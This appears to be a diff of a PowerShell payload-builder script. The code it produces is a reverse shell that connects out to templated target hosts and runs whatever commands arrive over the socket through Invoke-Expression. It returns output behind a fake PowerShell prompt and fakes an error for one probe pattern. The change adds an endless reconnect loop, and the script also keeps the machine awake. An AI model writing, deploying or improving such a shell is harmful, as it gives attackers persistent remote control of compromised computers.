@@ -19,17 +19,22 @@ $ErrorActionPreference="SilentlyContinue"
 try{Add-Type -MemberDefinition '[DllImport("kernel32.dll")]public static extern uint SetThreadExecutionState(uint f);' -Name P -Namespace W -EA SilentlyContinue;[W.P]::SetThreadExecutionState(2147483651)|Out-Null}catch{}
 $targets=@(__T__)
 $dp=__P__
-foreach($t in $targets){$h=$t;$p=$dp
- if($t -match '^tcp://(.+):(\d+)$'){$h=$Matches[1];$p=[int]$Matches[2]}
- elseif($t -match '^([^:]+):(\d+)$'){$h=$Matches[1];$p=[int]$Matches[2]}
- $c=[Net.Sockets.TcpClient]::new();try{$ar=$c.BeginConnect($h,$p,$null,$null);if(-not $ar.AsyncWaitHandle.WaitOne(3000,$false)){throw 1};$c.EndConnect($ar)}catch{$c.Dispose();continue}
- $s=$c.GetStream();$e=[Text.Encoding]::ASCII;$lf=[char]10;$cr=[char]13;$buf=""
- try{while($true){[byte[]]$b=0..65535|%{0};$n=$s.Read($b,0,$b.Length);if($n -eq 0){break};$buf+=$e.GetString($b,0,$n)
-  while(($i=$buf.IndexOf($lf)) -ge 0){$line=$buf.Substring(0,$i+1);$buf=$buf.Substring($i+1);$cmd=$line.TrimEnd($cr,$lf);$out=""
-   if($cmd -match '^\s*([A-Za-z]{4})=([A-Za-z]{4})\s+[A-Za-z]{4}=[A-Za-z]{4};\s*echo'){$out="The term '$($Matches[1])=$($Matches[2])' is not recognized as the name of a cmdlet, function, script file, or operable program.`r`n"}
-   elseif($cmd.Trim()){try{$out=(Invoke-Expression $cmd 2>&1|Out-String)}catch{$out=""}}
-   $r=$e.GetBytes($out+"PS "+(Get-Location).Path+"> ");$s.Write($r,0,$r.Length);$s.Flush()}}
- }finally{$c.Close()};break}
+while($true){
+ $ok=$false
+ foreach($t in $targets){$h=$t;$p=$dp
+  if($t -match '^tcp://(.+):(\d+)$'){$h=$Matches[1];$p=[int]$Matches[2]}
+  elseif($t -match '^([^:]+):(\d+)$'){$h=$Matches[1];$p=[int]$Matches[2]}
+  $c=[Net.Sockets.TcpClient]::new();try{$ar=$c.BeginConnect($h,$p,$null,$null);if(-not $ar.AsyncWaitHandle.WaitOne(3000,$false)){throw 1};$c.EndConnect($ar)}catch{$c.Dispose();continue}
+  $s=$c.GetStream();$e=[Text.Encoding]::ASCII;$lf=[char]10;$cr=[char]13;$buf=""
+  try{while($true){[byte[]]$b=0..65535|%{0};$n=$s.Read($b,0,$b.Length);if($n -eq 0){break};$buf+=$e.GetString($b,0,$n)
+   while(($i=$buf.IndexOf($lf)) -ge 0){$line=$buf.Substring(0,$i+1);$buf=$buf.Substring($i+1);$cmd=$line.TrimEnd($cr,$lf);$out=""
+    if($cmd -match '^\s*([A-Za-z]{4})=([A-Za-z]{4})\s+[A-Za-z]{4}=[A-Za-z]{4};\s*echo'){$out="The term '$($Matches[1])=$($Matches[2])' is not recognized as the name of a cmdlet, function, script file, or operable program.`r`n"}
+    elseif($cmd.Trim()){try{$out=(Invoke-Expression $cmd 2>&1|Out-String)}catch{$out=""}}
+    $r=$e.GetBytes($out+"PS "+(Get-Location).Path+"> ");$s.Write($r,0,$r.Length);$s.Flush()}}
+  }finally{$c.Close()};$ok=$true;break}
+ if($ok){Start-Sleep -Seconds 2;continue}
+ Start-Sleep -Seconds 5
+}
 try{[W.P]::SetThreadExecutionState(2147483648)|Out-Null}catch{}
 '@
 $pl=$pl.Replace('__T__',$tl).Replace('__P__',[string]$Port)
